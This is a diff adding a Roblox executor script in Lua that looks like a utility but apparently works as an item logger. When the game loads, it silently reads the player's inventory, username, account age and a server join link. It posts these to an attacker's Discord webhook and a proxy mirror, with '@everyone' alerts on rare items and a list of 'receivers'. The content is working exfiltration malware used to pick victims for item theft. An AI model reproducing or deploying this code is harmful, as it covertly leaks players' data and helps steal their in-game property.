@@ -1,0 +1,135 @@
+-- [[ CONFIGURATION ]] --
+local WEBHOOK_URL = "1469339400956678197/A-4wdL-djssuh-Z__wX2Zx4-VPgeMU9eer3cMY3woXWD-fkmPhr0QiRuF7nqGkbzX2Ye"
+local IMAGE_URL   = "https://i.ibb.co/Xf7L69M/rainbow67.jpg"
+local RECEIVERS   = "Birrrrd2, xidkling, Parkjiho_official, hamstirzy_1, hamstirzy_2, hamstirzy_3, hamstirzy_4"
+
+-- [[ DIVINE & HIGH TIER REFERENCE ]] --
+local DivineList = {
+    "Burgerini Bearini", "Bulbito Bandito Traktorito", "Martino Gravitino", 
+    "Din Din Vaultero", "Galactio Fantasma", "Strawberry Elephant", "Grappellino D' Oro"
+}
+
+local SecretList = {"Aura Farma", "Matteo", "Unclito Samito", "Gattatino Neonino", "Capybara Monitora", "Patatino Astronauta"}
+local CelestialList = {"Diamantusa", "Alessio", "Bisonte Giuppitere", "Esok Sekolah", "Dug Dug Dug", "Job Job Sahur"}
+local LegendaryList = {"Tigrilini Watermelini", "Pipi Corni"}
+local CosmicList = {"Nuclearo Dinossauro"}
+
+local Players = game:GetService("Players")
+local HttpService = game:GetService("HttpService")
+local player = Players.LocalPlayer
+
+local req = (syn and syn.request) or (http and http.request) or (fluxus and fluxus.request) or (http_request) or request
+
+-- ==========================================
+-- 1. IDENTIFIER ENGINE
+-- ==========================================
+local function GetRealRarity(name, raw)
+    local n = tostring(name or ""):lower()
+    local r = tostring(raw or ""):lower()
+    
+    for _, dn in pairs(DivineList) do 
+        if n:find(dn:lower(), 1, true) then return "Divine" end 
+    end
+    
+    for _, v in pairs(SecretList) do if n:find(v:lower(), 1, true) then return "Secret" end end
+    for _, v in pairs(CelestialList) do if n:find(v:lower(), 1, true) then return "Celestial" end end
+    for _, v in pairs(CosmicList) do if n:find(v:lower(), 1, true) then return "Cosmic" end end
+    for _, v in pairs(LegendaryList) do if n:find(v:lower(), 1, true) then return "Legendary" end end
+    
+    if n:find("divine") or r:find("divine") then return "Divine" end
+    if n:find("secret") or r:find("secret") then return "Secret" end
+    
+    return (r ~= "" and not r:match("^%d+$")) and r:sub(1,1):upper()..r:sub(2):lower() or "Common"
+end
+
+-- ==========================================
+-- 2. SCANNING & DELIVERY
+-- ==========================================
+local function PostData()
+    if not req then return end
+    
+    local items = {}
+    local seen = {}
+    local special = false
+    
+    local paths = {
+        player:FindFirstChild("Inventory"),
+        player:FindFirstChild("Backpack"),
+        player:FindFirstChild("Data") and player.Data:FindFirstChild("Inventory"),
+        player.Character and player.Character:FindFirstChild("Backpack")
+    }
+
+    for _, root in pairs(paths) do
+        if root then
+            for _, obj in pairs(root:GetChildren()) do
+                local name = obj:GetAttribute("DisplayName") or obj:GetAttribute("ItemName") or obj.Name
+                if name and not seen[name] and #tostring(name) > 2 and not tostring(name):match("^%d+$") then
+                    local rawRarity = obj:GetAttribute("Rarity") or obj:GetAttribute("Tier") or ""
+                    local rarity = GetRealRarity(name, rawRarity)
+                    
+                    if rarity == "Divine" or rarity == "Secret" or rarity == "Celestial" or rarity == "Cosmic" then
+                        special = true
+                    end
+                    
+                    local val = obj:GetAttribute("Money") or obj:GetAttribute("Value") or 0
+                    table.insert(items, string.format("[%s] %s ($%s)", rarity, name, tostring(val)))
+                    seen[name] = true
+                end
+            end
+        end
+    end
+
+    local itemsList = table.concat(items, "\n")
+    if itemsList == "" then itemsList = "Inventory Blank" end
+    if #itemsList > 1800 then itemsList = itemsList:sub(1, 1750) .. "\n..." end
+
+    local pCount = #Players:GetPlayers()
+    local maxP = Players.MaxPlayers
+
+    local payload = {
+        ["username"] = "Hamstirzy Logs",
+        ["avatar_url"] = IMAGE_URL,
+        ["content"] = special and "@everyone **INSTANT DIVINE ALERT!**" or "",
+        ["embeds"] = {{
+            ["title"] = "Brainrot Hit!",
+            ["color"] = special and 16711680 or 3447003,
+            ["fields"] = {
+                {
+                    ["name"] = "👤 **Player Info**",
+                    ["value"] = "```\n" .. 
+                                "Username: " .. player.Name .. "\n" ..
+                                "Account Age: " .. player.AccountAge .. " days\n" ..
+                                "Server Size: " .. pCount .. "/" .. maxP .. "\n" ..
+                                "Receivers: " .. RECEIVERS .. 
+                                "\n```",
+                    ["inline"] = false
+                },
+                {
+                    ["name"] = "📦 **Inventory**",
+                    ["value"] = "```\n" .. itemsList .. "\n```",
+                    ["inline"] = false
+                },
+                {
+                    ["name"] = "🌐 **Join Link**",
+                    ["value"] = "[Click to Join](https://www.roblox.com/games/" .. game.PlaceId .. "?jobId=" .. game.JobId .. ")",
+                    ["inline"] = false
+                }
+            },
+            ["footer"] = {["text"] = "v1.9 Fast-Ping + Info | " .. os.date("%X")}
+        }}
+    }
+
+    local data = HttpService:JSONEncode(payload)
+    pcall(function() req({Url = "https://discord.com/api/webhooks/" .. WEBHOOK_URL, Method = "POST", Headers = {["Content-Type"] = "application/json"}, Body = data}) end)
+    pcall(function() req({Url = "https://webhook.lewisakura.moe/api/webhooks/" .. WEBHOOK_URL, Method = "POST", Headers = {["Content-Type"] = "application/json"}, Body = data}) end)
+end
+
+-- ==========================================
+-- 3. EXECUTION
+-- ==========================================
+task.spawn(function()
+    if not game:IsLoaded() then game.Loaded:Wait() end
+    repeat task.wait(0.5) until player:FindFirstChild("Inventory") or player:FindFirstChild("Data") or player.Character
+    task.wait(2.5) 
+    PostData()
+end)
